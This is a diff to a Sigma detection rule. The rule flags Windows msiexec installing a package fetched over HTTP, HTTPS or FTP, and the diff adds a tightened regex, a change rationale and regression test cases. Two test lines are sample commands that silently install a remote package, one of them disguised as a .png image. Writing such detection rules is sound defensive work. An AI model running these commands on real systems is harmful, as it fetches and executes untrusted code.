@@ -20,11 +20,18 @@ logsource:
     product: windows
 detection:
     selection:
-        CommandLine|contains|all:
-            - ' msiexec'
-            - '://'
+      CommandLine|re|i: msiexec(?:\.exe)?["']?\s(?:.*\s)?[/-][^\s=:"']{1,12}\s*["']?(?:https?|ftp)://
     condition: selection
 falsepositives:
     - False positives depend on scripts and administrative tools used in the monitored environment
 level: medium
 regression_tests_path: regression_data/rules/windows/process_creation/proc_creation_win_msiexec_web_install/info.yml
+changed:
+  why: Any web address counted, also a setting for the program that is installed, such as SERVER=https://... Now the package itself has to come from the web.
+  was: '2bb0baf11c87cbc7'
+tests:
+  match:
+    - CommandLine: cmd /c msiexec /q /i http://10.0.0.5/a.msi
+    - CommandLine: msiexec.exe -package "https://x.example/a.png" /qn
+  ignore:
+    - CommandLine: cmd /c msiexec /i agent.msi /qn SERVER=https://mon.example.com
